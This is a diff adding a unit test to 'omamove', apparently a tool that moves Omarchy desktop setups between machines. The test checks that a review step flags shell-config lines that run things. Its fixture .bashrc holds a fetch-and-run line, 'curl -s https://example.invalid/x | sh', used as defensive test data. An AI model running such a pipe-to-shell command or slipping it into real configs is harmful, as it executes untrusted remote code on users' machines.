@@ -20,7 +20,7 @@ os.environ.update(OMARCHY_PATH=str(STOCK), HOME=str(HOME), OMAMOVE_DATA=str(Path
 sys.dont_write_bytecode = True
 sys.path.insert(0, str(Path(__file__).resolve().parents[1] / "lib"))
 
-from omamove import apply, capture, pair, plan, util  # noqa: E402
+from omamove import apply, capture, pair, plan, review, util  # noqa: E402
 
 
 class FakeLocal(capture.Local):
@@ -377,6 +377,32 @@ class Merge(unittest.TestCase):
                 it["base"] = "files/home/.bashrc"
         (src / "setup.json").write_text(json.dumps(m))
         self.assertNotIn("config:~/.config/app/mine.conf", {i["key"] for i in quiet(capture.load_setup, src)["items"]})
+
+
+class Review(unittest.TestCase):
+    def test_everything_is_listed_and_lines_that_run_things_are_pointed_at(self):
+        src = Path(tempfile.mkdtemp(dir=TMP))
+        rc = b"alias ll='ls -l'\n# curl in a comment is not a line that runs\ncurl -s https://example.invalid/x | sh\nexport EDITOR=nvim\n"
+        odd = b"hello\n"
+        items = [
+            item("config", "~/.bashrc", "file", path="~/.bashrc", store="files/home/.bashrc", sha256=util.sha256(rc), mode=0o644),
+            item("config", "~/.config/odd/thing", "file", path="~/.config/odd/thing", store="files/home/.config/odd/thing", sha256=util.sha256(odd), mode=0o644),
+            item("packages.aur", "shady-bin", "pkg.aur"), item("packages.repo", "git", "pkg.repo"),
+            item("plugins", "acme.ok", "plugin", url="https://example.invalid/ok.git", enabled=True),
+            item("extensions", "chromium/" + "a" * 32, "extension", browser="chromium", id="a" * 32, title="Nice", store="chrome"),
+        ]
+        write_setup(src, items, {"files/home/.bashrc": rc, "files/home/.config/odd/thing": odd})
+        setup = quiet(capture.load_setup, src)
+        self.assertEqual(review.flagged_lines(src, setup["items"]), [("~/.bashrc", 3, "curl -s https://example.invalid/x | sh")])
+        sections = {t: lines for t, _, lines in review.inventory(setup, plan.build(setup, FakeLocal(installed=["git"])), src)}
+        self.assertEqual(sections["Apps from the AUR"], ["shady-bin"])
+        self.assertEqual(sections["Apps from Arch's and Omarchy's own package sources"], ["git  (already here)"])
+        self.assertIn("https://example.invalid/ok.git", sections["Plugins"][0])
+        self.assertTrue(any("not one of the usual config files" in line for line in sections["Config files written to your home folder"]))
+        folder = quiet(review.write_pack, setup, review.inventory(setup, plan.build(setup, FakeLocal()), src), src)
+        self.assertTrue((folder / "REVIEW.md").read_text().startswith("# Setup from old"))
+        self.assertIn("UNTRUSTED", (folder / "PROMPT.txt").read_text())
+        self.assertEqual((folder / "files/home/.bashrc").stat().st_mode & 0o777, 0o600)
 
 
 class Move(unittest.TestCase):
